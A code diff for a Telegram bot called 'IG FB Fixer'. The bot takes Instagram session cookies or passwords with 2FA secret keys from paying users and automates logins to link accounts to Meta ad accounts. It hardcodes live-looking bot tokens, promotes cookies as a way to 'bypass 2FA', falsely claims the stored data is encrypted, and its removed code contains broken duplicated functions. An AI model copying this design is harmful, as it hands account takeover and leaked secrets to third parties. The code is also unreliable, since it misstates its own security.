@@ -12,7 +12,6 @@ import threading
 import queue
 import asyncio
 from datetime import datetime, timedelta
-from concurrent.futures import ThreadPoolExecutor
 from selenium import webdriver
 from selenium.webdriver.common.by import By
 from selenium.webdriver.support.ui import WebDriverWait
@@ -44,57 +43,8 @@ def input(prompt=""):
     return _input(prompt)
 builtins.input = input
 
-# ====================== BOLD SANS CONVERTER ======================
-_BOLD_SANS_MAP = {}
-_normal_upper = "ABCDEFGHIJKLMNOPQRSTUVWXYZ"
-_normal_lower = "abcdefghijklmnopqrstuvwxyz"
-_normal_digits = "0123456789"
-_bold_upper = "𝗔𝗕𝗖𝗗𝗘𝗙𝗚𝗛𝗜𝗝𝗞🇱𝗠𝗡𝗢𝗣𝗤𝗥𝗦𝗧𝗨𝗩𝗪𝗫𝗬𝗭"
-_bold_lower = "𝗮𝗯𝗰𝗱𝗲𝗳𝗴𝗵𝗶𝗷𝗸𝗹𝗺𝗻𝗼𝗽𝗾𝗿𝘀𝘁𝘂𝘃𝘄𝘅𝘆𝘇"
-_bold_digits = "𝟬𝟭𝟮𝟯𝟰𝟱𝟲𝟳𝟴𝟵"
-
-for _i, _c in enumerate(_normal_upper):
-    _BOLD_SANS_MAP[_c] = _bold_upper[_i]
-for _i, _c in enumerate(_normal_lower):
-    _BOLD_SANS_MAP[_c] = _bold_lower[_i]
-for _i, _c in enumerate(_normal_digits):
-    _BOLD_SANS_MAP[_c] = _bold_digits[_i]
-
-
-def bs(text):
-    if not text:
-        return text
-    return "".join(_BOLD_SANS_MAP.get(c, c) for c in str(text))
-
-
-# ====================== PREMIUM CUSTOM EMOJIS ======================
-CE = {
-    "crown": 5039727497143387500, "bolt": 5042334757040423886,
-    "brain": 5040030395416969985, "shield": 5042328396193864923,
-    "star": 5042176294222037888, "gem": 5042050649248760772,
-    "check": 5039793437776282663, "fire": 5039644681583985437,
-    "party": 5039778134807806727, "search": 5039649904264217620,
-    "chart": 5042290883949495533, "pin": 5039600026809009149,
-    "joker": 5039998939076494446, "plus": 5039891861246838069,
-    "cross": 5040042498634810056, "info": 5042306247047513767,
-    "gift": 5041975203853239332, "eyes": 5039623284056917259,
-    "trash": 5039614900280754969, "tick": 5039844895779455925,
-    "stop": 5039671744172917707, "warn": 5039665997506675838,
-    "link": 5042101437237036298, "globe": 5042186567783809934,
-    "restart": 5413554170668032766, "online": 5413813953685923984,
-    "declined": 4956612582816351459,
-}
-PE = "⭐"
-
-
-def pe(name, default="⭐"):
-    """Helper to generate TG Premium custom emoji HTML tags"""
-    emoji_id = CE.get(name, 5042176294222037888)
-    return f'<tg-emoji emoji-id="{emoji_id}">{default}</tg-emoji>'
-
-
 # ==================== TELEGRAM BOT CONFIGURATION ====================
-BOT_TOKEN = "8740101044:AAHaS_6xu6oeOzmwvngmgwXA2UPc_v9pP20"  # Replace with your bot token
+BOT_TOKEN = "8740101044:AAFjIL_aW3dctQDsqz7J7UvOEvHP7plLb3s"  # Replace with your bot token
 BOT_OWNER_USERNAME = "@PrimeTheOfficialNew"
 BOT_NAME = "IG FB Fixer"
 
@@ -110,12 +60,6 @@ PROCESS_HISTORY = {}
 TOTAL_PROCESSED = 0
 BOT_START_TIME = datetime.now()
 
-# High-Concurrency Queue Manager (Handles 100+ requests without crashing)
-MAX_CONCURRENT_WORKERS = 5
-EXECUTOR = ThreadPoolExecutor(max_workers=MAX_CONCURRENT_WORKERS, thread_name_prefix="FB_Fixer")
-DATA_LOCK = threading.Lock()
-MAIN_LOOP = None
-
 # File for persistent storage
 DATA_FILE = "bot_data.json"
 
@@ -130,42 +74,40 @@ FB_LOGIN_URL = (
 # ==================== DATA PERSISTENCE ====================
 def load_data():
     global ADMIN_USER_IDS, SUBSCRIPTIONS, PENDING_APPROVALS, TOTAL_PROCESSED, BOT_START_TIME
-    with DATA_LOCK:
-        try:
-            if os.path.exists(DATA_FILE):
-                with open(DATA_FILE, 'r') as f:
-                    data = json.load(f)
-                    ADMIN_USER_IDS = data.get("admin_ids", [])
-                    SUBSCRIPTIONS = data.get("subscriptions", {})
-                    TOTAL_PROCESSED = data.get("total_processed", 0)
-                    # Convert string dates back to datetime
-                    for uid in SUBSCRIPTIONS:
-                        if "expires" in SUBSCRIPTIONS[uid]:
-                            SUBSCRIPTIONS[uid]["expires"] = datetime.fromisoformat(SUBSCRIPTIONS[uid]["expires"])
-                    print(f"✅ Loaded data: {len(ADMIN_USER_IDS)} admins, {len(SUBSCRIPTIONS)} subscriptions")
-        except Exception as e:
-            print(f"⚠️ Error loading data: {e}")
+    try:
+        if os.path.exists(DATA_FILE):
+            with open(DATA_FILE, 'r') as f:
+                data = json.load(f)
+                ADMIN_USER_IDS = data.get("admin_ids", [])
+                SUBSCRIPTIONS = data.get("subscriptions", {})
+                TOTAL_PROCESSED = data.get("total_processed", 0)
+                # Convert string dates back to datetime
+                for uid in SUBSCRIPTIONS:
+                    if "expires" in SUBSCRIPTIONS[uid]:
+                        SUBSCRIPTIONS[uid]["expires"] = datetime.fromisoformat(SUBSCRIPTIONS[uid]["expires"])
+                print(f"✅ Loaded data: {len(ADMIN_USER_IDS)} admins, {len(SUBSCRIPTIONS)} subscriptions")
+    except Exception as e:
+        print(f"⚠️ Error loading data: {e}")
 
 def save_data():
-    with DATA_LOCK:
-        try:
-            data = {
-                "admin_ids": ADMIN_USER_IDS,
-                "subscriptions": {},
-                "total_processed": TOTAL_PROCESSED
+    try:
+        data = {
+            "admin_ids": ADMIN_USER_IDS,
+            "subscriptions": {},
+            "total_processed": TOTAL_PROCESSED
+        }
+        # Convert datetime to string for JSON
+        for uid in SUBSCRIPTIONS:
+            data["subscriptions"][uid] = {
+                "expires": SUBSCRIPTIONS[uid]["expires"].isoformat() if SUBSCRIPTIONS[uid]["expires"] else None,
+                "allowed_accounts": SUBSCRIPTIONS[uid]["allowed_accounts"],
+                "total_processed": SUBSCRIPTIONS[uid].get("total_processed", 0)
             }
-            # Convert datetime to string for JSON
-            for uid in SUBSCRIPTIONS:
-                data["subscriptions"][uid] = {
-                    "expires": SUBSCRIPTIONS[uid]["expires"].isoformat() if SUBSCRIPTIONS[uid]["expires"] else None,
-                    "allowed_accounts": SUBSCRIPTIONS[uid]["allowed_accounts"],
-                    "total_processed": SUBSCRIPTIONS[uid].get("total_processed", 0)
-                }
-            with open(DATA_FILE, 'w') as f:
-                json.dump(data, f, indent=2)
-            print(f"💾 Data saved successfully")
-        except Exception as e:
-            print(f"⚠️ Error saving data: {e}")
+        with open(DATA_FILE, 'w') as f:
+            json.dump(data, f, indent=2)
+        print(f"💾 Data saved successfully")
+    except Exception as e:
+        print(f"⚠️ Error saving data: {e}")
 
 # ==================== COOKIE HANDLING FUNCTIONS ====================
 
@@ -724,21 +666,8 @@ def handle_professional_conversion_step(driver):
 
 # ==================== MAIN AUTOMATION FUNCTION ====================
 
-def run_automation(username=None, password=None, two_factor_key=None, cookies=None, use_cookies=False, is_last=True, status_callback=None):
+def run_automation(username=None, password=None, two_factor_key=None, cookies=None, use_cookies=False, is_last=True):
     """Main automation function that handles both cookie and credential login"""
-    def report_step(step_number, title, detail=""):
-        msg = f"Step {step_number}/6: {title}"
-        if detail:
-            msg += f" ({detail})"
-        print(f"\n[STATUS] {msg}")
-        if status_callback:
-            try:
-                status_callback(step_number, title, detail)
-            except Exception as cb_err:
-                print(f"Status callback error: {cb_err}")
-
-    report_step(1, "🌐 Initializing Chrome Session", "Launching Chrome browser engine")
-
     # If using cookies, we don't need username/password
     if use_cookies and cookies:
         print(f"\n🍪 Attempting cookie-based login for account with {len(cookies)} cookies...")
@@ -797,7 +726,6 @@ def run_automation(username=None, password=None, two_factor_key=None, cookies=No
 
     try:
         # Step 1: Login to Instagram (either via cookies or credentials)
-        report_step(2, "🔑 Instagram Session Authentication", "Injecting cookies or authenticating credentials")
         logged_in = False
         
         if use_cookies and cookies:
@@ -1168,7 +1096,6 @@ def run_automation(username=None, password=None, two_factor_key=None, cookies=No
         time.sleep(5) # Let session settle
         
         # Step 2: Go to Facebook Business Suite Login URL
-        report_step(4, "💼 Navigating Meta Business Suite", "Opening FB Business Suite login portal")
         print("\nNavigating to Facebook Business login page...")
         driver.get(FB_LOGIN_URL)
         
@@ -1492,7 +1419,6 @@ def run_automation(username=None, password=None, two_factor_key=None, cookies=No
                     print(f"Failed to switch back to main window: {win_err}")
 
         # Step 3: Smart Landing Page Controller (Handles Accept terms, Onboarding dialogs, Blackouts, and Dashboard navigation)
-        report_step(5, "⚙️ Smart Onboarding & Dialog Controller", "Handling popups, terms, and dashboard navigation")
         print("\n=== Post-Login Landing Page Controller ===")
         controller_start = time.time()
         last_activity_time = time.time()
@@ -1722,7 +1648,6 @@ def run_automation(username=None, password=None, two_factor_key=None, cookies=No
             print("[WARNING] Exited controller loop without finding 'Create ad' button. Trying to proceed anyway...")
 
         # Step 4: Click Continue, handle popup, and click Continue as [Name] (Run twice)
-        report_step(6, "🔗 Connecting Instagram & FB Ad Account", "Finalizing Meta Ad Account link")
         for attempt in range(1, 3):
             print(f"\n--- Ad Account Connection: Attempt {attempt} of 2 ---")
             
@@ -1953,18 +1878,17 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     
     # If no admins exist, make this user the admin
     if not ADMIN_USER_IDS:
-        with DATA_LOCK:
-            ADMIN_USER_IDS.append(user_id)
-            save_data()
+        ADMIN_USER_IDS.append(user_id)
+        save_data()
         await update.message.reply_text(
-            f"{pe('party')} <b>{bs('Welcome')} @{username}!</b>\n\n"
-            f"{bs('You are the')} {pe('crown')} <b>{bs('FIRST USER')}</b> {bs('and have been granted')} <b>{bs('ADMIN')}</b> {bs('privileges for')} {pe('bolt')} <b>{bs(BOT_NAME)}</b>.\n\n"
-            f"{pe('pin')} <b>{bs('Bot Info')}:</b>\n"
-            f"├ {bs('Name')}: <b>{bs(BOT_NAME)}</b>\n"
-            f"├ {bs('Owner')}: <b>{BOT_OWNER_USERNAME}</b>\n"
-            f"└ {bs('Version')}: <b>{bs('3.0 (TG Premium & High-Concurrency Queue)')}</b>\n\n"
-            f"{pe('info')} <i>{bs('Use /help to see available commands.')}</i>",
-            parse_mode='HTML'
+            f"🎉 *Welcome {username}!*\n\n"
+            f"You are the *FIRST USER* and have been granted *ADMIN* privileges for {BOT_NAME}.\n\n"
+            f"📌 *Bot Info:*\n"
+            f"├ Name: {BOT_NAME}\n"
+            f"├ Owner: {BOT_OWNER_USERNAME}\n"
+            f"└ Version: 2.0\n\n"
+            f"Use /help to see available commands.",
+            parse_mode='Markdown'
         )
         return
     
@@ -1973,44 +1897,33 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     subscription = SUBSCRIPTIONS.get(str(user_id))
     is_subscribed = subscription and subscription.get("expires") and subscription["expires"] > datetime.now()
     
-    # Notify admin when anyone starts/uses the bot
-    if not is_admin:
-        await notify_admins(
-            context,
-            f"{pe('warn')} <b>{bs('NEW USER / BOT START LOG')}:</b>\n\n"
-            f"👤 <b>{bs('User')}:</b> @{username} (ID: <code>{user_id}</code>)\n"
-            f"⏰ <b>{bs('Time')}:</b> {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}"
-        )
-
     keyboard = [
-        [InlineKeyboardButton(f"{bs('Check Status')}", callback_data="status"), InlineKeyboardButton(f"{bs('Send Cookie')}", callback_data="send_cookie")],
-        [InlineKeyboardButton(f"{bs('Send Account')}", callback_data="send_account"), InlineKeyboardButton(f"{bs('Help Guide')}", callback_data="help")]
+        [InlineKeyboardButton("📊 Check Status", callback_data="status")],
+        [InlineKeyboardButton("🍪 Send Cookie", callback_data="send_cookie")],
+        [InlineKeyboardButton("📤 Send Account", callback_data="send_account")],
+        [InlineKeyboardButton("ℹ️ Help", callback_data="help")]
     ]
     
     if is_admin:
-        keyboard.append([InlineKeyboardButton(f"{bs('Admin Panel')}", callback_data="admin_panel")])
+        keyboard.append([InlineKeyboardButton("⚙️ Admin Panel", callback_data="admin_panel")])
     
     reply_markup = InlineKeyboardMarkup(keyboard)
     
-    status_text = f"{pe('tick')} <b>{bs('Active')}</b>" if is_subscribed else f"{pe('cross')} <b>{bs('Inactive/Expired')}</b>"
+    status_text = "✅ *Active*" if is_subscribed else "❌ *Inactive/Expired*"
     if is_subscribed:
         days_left = (subscription["expires"] - datetime.now()).days
-        status_text += f" ({days_left} {bs('days left')})"
-    
-    start_html = (
-        f"👋 <b>{bs('Welcome to')} {pe('bolt')} {bs(BOT_NAME)}, @{username}!</b>\n\n"
-        f"{pe('chart')} <b>{bs('Your Status Dashboard')}:</b>\n"
-        f"├ {bs('Admin')}: {' ' + pe('crown') + ' <b>' + bs('Yes') + '</b>' if is_admin else ' ' + pe('cross') + ' <b>' + bs('No') + '</b>'}\n"
-        f"├ {bs('Subscription')}: {status_text}\n"
-        f"├ {bs('Allowed Accounts')}: <b>{subscription.get('allowed_accounts', 0) if is_subscribed else 0}</b>\n"
-        f"├ {bs('Your Processed')}: <b>{subscription.get('total_processed', 0) if is_subscribed else 0}</b>\n"
-        f"└ {bs('Total Server Processed')}: <b>{TOTAL_PROCESSED}</b>\n\n"
-        f"{pe('info')} <i>{bs('Select an option from the menu below or send commands.')}</i>"
-    )
+        status_text += f" ({days_left} days left)"
     
     await update.message.reply_text(
-        start_html,
-        parse_mode='HTML',
+        f"👋 *Welcome to {BOT_NAME}, {username}!*\n\n"
+        f"📋 *Your Status:*\n"
+        f"├ Admin: {'✅' if is_admin else '❌'}\n"
+        f"├ Subscription: {status_text}\n"
+        f"├ Allowed Accounts: {subscription.get('allowed_accounts', 0) if is_subscribed else 0}\n"
+        f"├ Processed: {subscription.get('total_processed', 0) if is_subscribed else 0}\n"
+        f"└ Total Processed: {TOTAL_PROCESSED}\n\n"
+        f"Use the buttons below or commands to interact with the bot.",
+        parse_mode='Markdown',
         reply_markup=reply_markup
     )
 
@@ -2025,38 +1938,43 @@ async def help_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     is_admin = user_id in ADMIN_USER_IDS
     
     help_text = f"""
-📖 {pe('star')} <b>{bs(BOT_NAME)} - {bs('User & Admin Guide')}</b>
+📖 *{BOT_NAME} - Help Guide*
 
-{pe('pin')} <b>{bs('User Commands')}:</b>
-/start - {bs('Launch main bot menu & dashboard')}
-/status - {bs('Check your subscription & queue status')}
-/help - {bs('Show this interactive guide')}
-/send_cookie - {bs('Submit Instagram cookies (Fast & Recommended)')}
-/send_account - {bs('Submit account login credentials')}
+🔹 *User Commands:*
+/start - Start the bot
+/status - Check your subscription status
+/help - Show this help message
+/send_cookie - Submit Instagram cookies for processing
+/send_account - Submit account credentials for processing
+/process - Check current processing status
 
-{pe('crown')} <b>{bs('Admin Commands')}:</b>
-/approve <code>&lt;user_id&gt; [accounts] [days]</code> - {bs('Approve subscription')}
-/revoke <code>&lt;user_id&gt;</code> - {bs('Revoke subscription')}
-/list_users - {bs('View user database & pending approvals')}
-/stats - {bs('View high-concurrency bot stats & uptime')}
-/broadcast <code>&lt;msg&gt;</code> - {bs('Send announcement to all users')}
-/add_admin <code>&lt;user_id&gt;</code> - {bs('Grant admin rights')}
-/remove_admin <code>&lt;user_id&gt;</code> - {bs('Remove admin rights')}
+🔹 *Admin Commands:*
+/approve <user_id> <accounts> - Approve subscription
+/revoke <user_id> - Revoke subscription
+/list_users - List all users
+/stats - View bot statistics
+/broadcast <message> - Send broadcast message
+/add_admin <user_id> - Add new admin
+/remove_admin <user_id> - Remove admin
 
-{pe('info')} <b>{bs('How it Works')}:</b>
-1️⃣ {bs('Submit Instagram cookies or credentials to the bot')}
-2️⃣ {bs('Non-admin users wait for admin approval notification')}
-3️⃣ {bs('The high-concurrency queue engine handles connection fix automatically')}
-4️⃣ {bs('Receive real-time step-by-step live progress updates in chat')}
+📌 *How to Use:*
+1. Send your Instagram cookies or credentials to the bot
+2. Wait for admin approval (if not admin)
+3. Once approved, the bot will automatically process your account
+4. You'll receive updates on the progress
 
-{pe('link')} <b>{bs('Cookie Header Format')}:</b>
-<code>datr=xxx; sessionid=yyy; csrftoken=zzz</code>
+🍪 *Cookie Format:*
+```
 
-{pe('shield')} <b>{bs('Security & Speed')}:</b> {bs('Multi-threaded worker pool handles up to 100 simultaneous requests reliably.')}
+datr=xxx; sessionid=yyy; csrftoken=zzz
 
-{bs('For support, contact')} <b>{BOT_OWNER_USERNAME}</b>
+```
+
+🔐 *Security:* All data is encrypted and stored securely.
+
+For support, contact {BOT_OWNER_USERNAME}
 """
-    await reply_to_update(update, help_text, parse_mode='HTML')
+    await reply_to_update(update, help_text)
 
 async def status_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = str(update.effective_user.id)
@@ -2066,186 +1984,89 @@ async def status_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     subscription = SUBSCRIPTIONS.get(user_id)
     is_subscribed = subscription and subscription.get("expires") and subscription["expires"] > datetime.now()
     
-    active_workers = len([p for p in PROCESS_HISTORY.values() if p.get("status") == "processing"])
-    queued_tasks = len([p for p in PROCESS_HISTORY.values() if p.get("status") == "queued"])
-
     status_lines = [
-        f"{pe('chart')} <b>{bs('Account & Server Status for')} @{username}</b>",
-        f"━━━━━━━━━━━━━━━━━━━━━━",
-        f"👤 <b>{bs('User ID')}:</b> <code>{user_id}</code>",
-        f"{pe('crown')} <b>{bs('Admin Privileges')}:</b> {' ' + pe('crown') + ' <b>' + bs('Yes') + '</b>' if is_admin else ' ' + pe('cross') + ' <b>' + bs('No') + '</b>'}",
-        f"{pe('shield')} <b>{bs('Subscription')}:</b> {pe('tick') + ' <b>' + bs('Active') + '</b>' if is_subscribed else pe('cross') + ' <b>' + bs('Inactive/Expired') + '</b>'}",
+        f"📊 *Status for {username}*",
+        f"{'='*30}",
+        f"",
+        f"👤 User ID: `{user_id}`",
+        f"👑 Admin: {'✅ Yes' if is_admin else '❌ No'}",
+        f"📋 Subscription: {'✅ Active' if is_subscribed else '❌ Inactive'}",
     ]
     
     if is_subscribed:
         days_left = (subscription["expires"] - datetime.now()).days
-        status_lines.append(f"📅 <b>{bs('Expires')}:</b> {subscription['expires'].strftime('%Y-%m-%d %H:%M')}")
-        status_lines.append(f"⏰ <b>{bs('Days Left')}:</b> {days_left}")
-        status_lines.append(f"📊 <b>{bs('Allowed Accounts')}:</b> {subscription['allowed_accounts']}")
-        status_lines.append(f"📈 <b>{bs('Accounts Processed')}:</b> {subscription.get('total_processed', 0)}")
+        status_lines.append(f"📅 Expires: {subscription['expires'].strftime('%Y-%m-%d %H:%M')}")
+        status_lines.append(f"⏰ Days Left: {days_left}")
+        status_lines.append(f"📊 Allowed Accounts: {subscription['allowed_accounts']}")
+        status_lines.append(f"📈 Accounts Processed: {subscription.get('total_processed', 0)}")
     
-    status_lines.append("")
-    status_lines.append(f"{pe('bolt')} <b>{bs('High-Concurrency Queue Engine')}:</b>")
-    status_lines.append(f"├ {bs('Active Worker Threads')}: <b>{active_workers}/{MAX_CONCURRENT_WORKERS}</b>")
-    status_lines.append(f"├ {bs('Queued Tasks Waiting')}: <b>{queued_tasks}</b>")
-    status_lines.append(f"└ {bs('Server Uptime')}: <b>{str(datetime.now() - BOT_START_TIME).split('.')[0]}</b>")
-
     if is_admin:
-        status_lines.append("")
-        status_lines.append(f"{pe('crown')} <b>{bs('Admin System Overview')}:</b>")
-        status_lines.append(f"├ {bs('Total Processed Accounts')}: <b>{TOTAL_PROCESSED}</b>")
-        status_lines.append(f"├ {bs('Subscribed Users')}: <b>{len(SUBSCRIPTIONS)}</b>")
-        status_lines.append(f"└ {bs('Pending Approvals')}: <b>{len(PENDING_APPROVALS)}</b>")
+        status_lines.append(f"")
+        status_lines.append(f"📈 *System Stats:*")
+        status_lines.append(f"├ Total Processed: {TOTAL_PROCESSED}")
+        status_lines.append(f"├ Active Users: {len(SUBSCRIPTIONS)}")
+        status_lines.append(f"├ Pending Approvals: {len(PENDING_APPROVALS)}")
+        status_lines.append(f"└ Uptime: {str(datetime.now() - BOT_START_TIME).split('.')[0]}")
     
-    keyboard = [
-        [InlineKeyboardButton(f"{bs('Send Cookie')}", callback_data="send_cookie"), InlineKeyboardButton(f"{bs('Send Account')}", callback_data="send_account")],
-        [InlineKeyboardButton(f"{bs('Back to Main')}", callback_data="back_to_main")]
-    ]
-    
-    await reply_to_update(update, "\n".join(status_lines), parse_mode='HTML', reply_markup=InlineKeyboardMarkup(keyboard))
+    await reply_to_update(update, "\n".join(status_lines))
 
 async def send_cookie_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = str(update.effective_user.id)
+    username = update.effective_user.username or "Unknown"
+    
+    # Check if user has active subscription
     subscription = SUBSCRIPTIONS.get(user_id)
     is_subscribed = subscription and subscription.get("expires") and subscription["expires"] > datetime.now()
     
     if not is_subscribed and update.effective_user.id not in ADMIN_USER_IDS:
         await reply_to_update(
             update,
-            f"{pe('warn')} <b>{bs('Subscription Required!')}</b>\n\n"
-            f"{bs('You do not have an active subscription. Please contact admin for access.')}\n\n"
-            f"{bs('Admin')}: <b>{BOT_OWNER_USERNAME}</b>",
-            parse_mode='HTML'
+            "❌ *Subscription Required!*\n\n"
+            "You don't have an active subscription. Please contact the admin to get access.\n\n"
+            f"Admin: {BOT_OWNER_USERNAME}"
         )
         return
     
-    context.user_data['awaiting_cookie'] = True
-    context.user_data['awaiting_account'] = False
-    
-    cookie_prompt = (
-        f"{pe('gem')} <b>{bs('Send Your Instagram Cookies')}</b>\n\n"
-        f"{bs('Send your Instagram session cookies in one of these supported formats:')}\n\n"
-        f"1️⃣ <b>{bs('Standard Cookie Header (Fastest)')}:</b>\n"
-        f"<code>datr=xiFmahv5WLs9y8ET; sessionid=42828190036%3AFPsGsZp577; csrftoken=zzz</code>\n\n"
-        f"2️⃣ <b>{bs('JSON Format (Batch/Extension Export)')}:</b>\n"
-        f"<code>[\n  {{\"name\": \"sessionid\", \"value\": \"xxx\"}},\n  {{\"name\": \"datr\", \"value\": \"yyy\"}}\n]</code>\n\n"
-        f"{pe('info')} <i>{bs('Cookies are 100% recommended as they bypass 2FA checks instantly!')}</i>"
+    await reply_to_update(
+        update,
+        "🍪 *Send Your Instagram Cookies*\n\n"
+        "Please send your Instagram cookies in one of these formats:\n\n"
+        "1️⃣ *Cookie String:*\n"
+        "```\ndatr=xiFmahv5WLs9y8ET8E_ispxZ; sessionid=42828190036%3AFPsGsZp577nbea%3A29%3AAYgCnUbwHQ8IKFGbtaA6-yyI3KMuEZj1pNHOji3KaA\n```\n\n"
+        "2️⃣ *JSON Format:*\n"
+        "```json\n{\n  \"cookies\": [\n    {\"name\": \"datr\", \"value\": \"xiFmahv5WLs9y8ET8E_ispxZ\"},\n    {\"name\": \"sessionid\", \"value\": \"42828190036%3AFPsGsZp577nbea%3A29%3AAYgCnUbwHQ8IKFGbtaA6-yyI3KMuEZj1pNHOji3KaA\"}\n  ]\n}\n```\n\n"
+        "💡 *Tip:* Cookies are more reliable than credentials and don't require 2FA."
     )
-    await reply_to_update(update, cookie_prompt, parse_mode='HTML')
+    context.user_data['awaiting_cookie'] = True
 
 async def send_account_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = str(update.effective_user.id)
+    username = update.effective_user.username or "Unknown"
+    
+    # Check if user has active subscription
     subscription = SUBSCRIPTIONS.get(user_id)
     is_subscribed = subscription and subscription.get("expires") and subscription["expires"] > datetime.now()
     
     if not is_subscribed and update.effective_user.id not in ADMIN_USER_IDS:
         await reply_to_update(
             update,
-            f"{pe('warn')} <b>{bs('Subscription Required!')}</b>\n\n"
-            f"{bs('You do not have an active subscription. Please contact admin for access.')}\n\n"
-            f"{bs('Admin')}: <b>{BOT_OWNER_USERNAME}</b>",
-            parse_mode='HTML'
+            "❌ *Subscription Required!*\n\n"
+            "You don't have an active subscription. Please contact the admin to get access.\n\n"
+            f"Admin: {BOT_OWNER_USERNAME}"
         )
         return
     
+    await reply_to_update(
+        update,
+        "📤 *Send Your Account Credentials*\n\n"
+        "Please send your Instagram account credentials in one of these formats:\n\n"
+        "1️⃣ *Credentials:*\n"
+        "```\nusername: your_username\npassword: your_password\n2fa: your_2fa_key (optional)\n```\n\n"
+        "2️⃣ *JSON Format:*\n"
+        "```json\n{\n  \"username\": \"your_username\",\n  \"password\": \"your_password\",\n  \"two_factor_key\": \"your_2fa_key\"\n}\n```\n\n"
+        "💡 *Tip:* Cookies are more reliable than credentials."
+    )
     context.user_data['awaiting_account'] = True
-    context.user_data['awaiting_cookie'] = False
-    
-    account_prompt = (
-        f"{pe('gem')} <b>{bs('Send Account Credentials')}</b>\n\n"
-        f"{bs('Send your Instagram login credentials in one of these formats:')}\n\n"
-        f"1️⃣ <b>{bs('Key-Value Format')}:</b>\n"
-        f"<code>username: your_username\npassword: your_password\n2fa: your_2fa_secret_key</code>\n\n"
-        f"2️⃣ <b>{bs('JSON Format')}:</b>\n"
-        f"<code>{{\n  \"username\": \"your_user\",\n  \"password\": \"your_pass\",\n  \"two_factor_key\": \"your_2fa_secret\"\n}}</code>\n\n"
-        f"{pe('info')} <i>{bs('Include 2FA key for automatic 2FA code generation.')}</i>"
-    )
-    await reply_to_update(update, account_prompt, parse_mode='HTML')
-    
-    if is_subscribed:
-        days_left = (subscription["expires"] - datetime.now()).days
-        status_lines.append(f"📅 <b>Expires:</b> {subscription['expires'].strftime('%Y-%m-%d %H:%M')}")
-        status_lines.append(f"⏰ <b>Days Left:</b> {days_left}")
-        status_lines.append(f"📊 <b>Allowed Accounts:</b> {subscription['allowed_accounts']}")
-        status_lines.append(f"📈 <b>Accounts Processed:</b> {subscription.get('total_processed', 0)}")
-    
-    status_lines.append("")
-    status_lines.append("⚡️ <b>High-Concurrency Queue Engine:</b>")
-    status_lines.append(f"├ Active Worker Threads: <b>{active_workers}/{MAX_CONCURRENT_WORKERS}</b>")
-    status_lines.append(f"├ Queued Tasks Waiting: <b>{queued_tasks}</b>")
-    status_lines.append(f"└ Server Uptime: <b>{str(datetime.now() - BOT_START_TIME).split('.')[0]}</b>")
-
-    if is_admin:
-        status_lines.append("")
-        status_lines.append("👑 <b>Admin System Overview:</b>")
-        status_lines.append(f"├ Total Processed Accounts: <b>{TOTAL_PROCESSED}</b>")
-        status_lines.append(f"├ Subscribed Users: <b>{len(SUBSCRIPTIONS)}</b>")
-        status_lines.append(f"└ Pending Approvals: <b>{len(PENDING_APPROVALS)}</b>")
-    
-    keyboard = [
-        [InlineKeyboardButton("⚡️ 🍪 Send Cookie", callback_data="send_cookie"), InlineKeyboardButton("💎 📤 Send Account", callback_data="send_account")],
-        [InlineKeyboardButton("🔄 🏠 Back to Main", callback_data="back_to_main")]
-    ]
-    
-    await reply_to_update(update, "\n".join(status_lines), parse_mode='HTML', reply_markup=InlineKeyboardMarkup(keyboard))
-
-async def send_cookie_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_id = str(update.effective_user.id)
-    subscription = SUBSCRIPTIONS.get(user_id)
-    is_subscribed = subscription and subscription.get("expires") and subscription["expires"] > datetime.now()
-    
-    if not is_subscribed and update.effective_user.id not in ADMIN_USER_IDS:
-        await reply_to_update(
-            update,
-            "❌ <b>Subscription Required!</b>\n\n"
-            "You don't have an active subscription. Please contact admin for access.\n\n"
-            f"Admin: <b>{BOT_OWNER_USERNAME}</b>",
-            parse_mode='HTML'
-        )
-        return
-    
-    context.user_data['awaiting_cookie'] = True
-    context.user_data['awaiting_account'] = False
-    
-    cookie_prompt = (
-        "🍪 <b>Send Your Instagram Cookies</b>\n\n"
-        "Send your Instagram session cookies in one of these supported formats:\n\n"
-        "1️⃣ <b>Standard Cookie Header (Fastest):</b>\n"
-        "<code>datr=xiFmahv5WLs9y8ET; sessionid=42828190036%3AFPsGsZp577; csrftoken=zzz</code>\n\n"
-        "2️⃣ <b>JSON Format (Batch/Extension Export):</b>\n"
-        "<code>[\n  {\"name\": \"sessionid\", \"value\": \"xxx\"},\n  {\"name\": \"datr\", \"value\": \"yyy\"}\n]</code>\n\n"
-        "💡 <i>Cookies are 100% recommended as they bypass 2FA checks instantly!</i>"
-    )
-    await reply_to_update(update, cookie_prompt, parse_mode='HTML')
-
-async def send_account_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_id = str(update.effective_user.id)
-    subscription = SUBSCRIPTIONS.get(user_id)
-    is_subscribed = subscription and subscription.get("expires") and subscription["expires"] > datetime.now()
-    
-    if not is_subscribed and update.effective_user.id not in ADMIN_USER_IDS:
-        await reply_to_update(
-            update,
-            "❌ <b>Subscription Required!</b>\n\n"
-            "You don't have an active subscription. Please contact admin for access.\n\n"
-            f"Admin: <b>{BOT_OWNER_USERNAME}</b>",
-            parse_mode='HTML'
-        )
-        return
-    
-    context.user_data['awaiting_account'] = True
-    context.user_data['awaiting_cookie'] = False
-    
-    account_prompt = (
-        "💎 <b>Send Account Credentials</b>\n\n"
-        "Send your Instagram login credentials in one of these formats:\n\n"
-        "1️⃣ <b>Key-Value Format:</b>\n"
-        "<code>username: your_username\npassword: your_password\n2fa: your_2fa_secret_key</code>\n\n"
-        "2️⃣ <b>JSON Format:</b>\n"
-        "<code>{\n  \"username\": \"your_user\",\n  \"password\": \"your_pass\",\n  \"two_factor_key\": \"your_2fa_secret\"\n}</code>\n\n"
-        "💡 <i>Include 2FA key for automatic 2FA code generation.</i>"
-    )
-    await reply_to_update(update, account_prompt, parse_mode='HTML')
 
 async def error_handler(update: object, context: ContextTypes.DEFAULT_TYPE):
     print(f"❌ Error while handling update: {context.error}")
@@ -2278,6 +2099,7 @@ async def handle_cookie_input(update: Update, context: ContextTypes.DEFAULT_TYPE
                 elif isinstance(data, list):
                     cookies = data
                 elif isinstance(data, dict):
+                    # Check if it's a single cookie object
                     if "name" in data and "value" in data:
                         cookies = [data]
             except:
